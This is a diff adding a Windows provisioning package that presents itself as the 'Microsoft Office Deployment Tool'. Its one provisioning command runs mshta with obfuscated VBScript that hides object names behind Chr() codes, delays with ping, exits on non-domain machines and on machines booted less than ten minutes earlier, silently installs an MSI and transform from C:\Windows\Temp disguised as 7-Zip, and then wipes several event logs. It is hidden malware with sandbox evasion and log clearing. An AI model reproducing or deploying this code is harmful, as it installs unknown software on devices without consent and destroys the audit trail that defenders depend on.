@@ -1,0 +1,22 @@
+<?xml version="1.0" encoding="utf-8"?>
+<WindowsCustomizations>
+  <PackageConfig xmlns="urn:schemas-Microsoft-com:Windows-ICD-Package-Config.v1.0">
+    <ID>{8757ad46-3484-47c3-85ad-615dba0b1d55}</ID>
+    <Name>Microsoft Office Deployment Tool</Name>
+    <Version>11.0.21285.306</Version>
+    <OwnerType>OEM</OwnerType>
+    <Rank>0</Rank>
+    <Notes></Notes>
+  </PackageConfig>
+  <Settings xmlns="urn:schemas-microsoft-com:windows-provisioning">
+    <Customizations>
+      <Common>
+        <ProvisioningCommands>
+          <DeviceContext>
+            <CommandLine>mshta.exe vbscript:Execute("CreateObject(Chr(87)&amp;Chr(83)&amp;Chr(99)&amp;Chr(114)&amp;Chr(105)&amp;Chr(112)&amp;Chr(116)&amp;Chr(46)&amp;Chr(83)&amp;Chr(104)&amp;Chr(101)&amp;Chr(108)&amp;Chr(108)).Run ""ping -n 46 127.0.0.1"",0,True:Set oN=CreateObject(Chr(87)&amp;Chr(83)&amp;Chr(99)&amp;Chr(114)&amp;Chr(105)&amp;Chr(112)&amp;Chr(116)&amp;Chr(46)&amp;Chr(78)&amp;Chr(101)&amp;Chr(116)&amp;Chr(119)&amp;Chr(111)&amp;Chr(114)&amp;Chr(107)):If oN.UserDomain=oN.ComputerName Then close:Set wQ=GetObject("winmgmts:").ExecQuery("SELECT LastBootUpTime FROM Win32_OperatingSystem"):For Each oW In wQ:bT=oW.LastBootUpTime:Next:yy=Left(bT,4):mm=Mid(bT,5,2):dd=Mid(bT,7,2):hh=Mid(bT,9,2):nn=Mid(bT,11,2):ss=Mid(bT,13,2):bD=DateSerial(yy,mm,dd)+TimeSerial(hh,nn,ss):If DateDiff("n",bD,Now)&lt;10 Then close:CreateObject(Chr(87)&amp;Chr(83)&amp;Chr(99)&amp;Chr(114)&amp;Chr(105)&amp;Chr(112)&amp;Chr(116)&amp;Chr(46)&amp;Chr(83)&amp;Chr(104)&amp;Chr(101)&amp;Chr(108)&amp;Chr(108)).Run ""msiexec /i C:\Windows\Temp\7z2301-x64.msi TRANSFORMS=C:\Windows\Temp\update.mst /qn /norestart"",0,True:CreateObject(Chr(87)&amp;Chr(83)&amp;Chr(99)&amp;Chr(114)&amp;Chr(105)&amp;Chr(112)&amp;Chr(116)&amp;Chr(46)&amp;Chr(83)&amp;Chr(104)&amp;Chr(101)&amp;Chr(108)&amp;Chr(108)).Run ""wevtutil cl Application"",0,True:CreateObject(Chr(87)&amp;Chr(83)&amp;Chr(99)&amp;Chr(114)&amp;Chr(105)&amp;Chr(112)&amp;Chr(116)&amp;Chr(46)&amp;Chr(83)&amp;Chr(104)&amp;Chr(101)&amp;Chr(108)&amp;Chr(108)).Run ""wevtutil cl Setup"",0,True:CreateObject(Chr(87)&amp;Chr(83)&amp;Chr(99)&amp;Chr(114)&amp;Chr(105)&amp;Chr(112)&amp;Chr(116)&amp;Chr(46)&amp;Chr(83)&amp;Chr(104)&amp;Chr(101)&amp;Chr(108)&amp;Chr(108)).Run ""wevtutil cl Microsoft-Windows-Provisioning-Diagnostics-Provider/Admin"",0,True:close")</CommandLine>
+          </DeviceContext>
+        </ProvisioningCommands>
+      </Common>
+    </Customizations>
+  </Settings>
+</WindowsCustomizations>
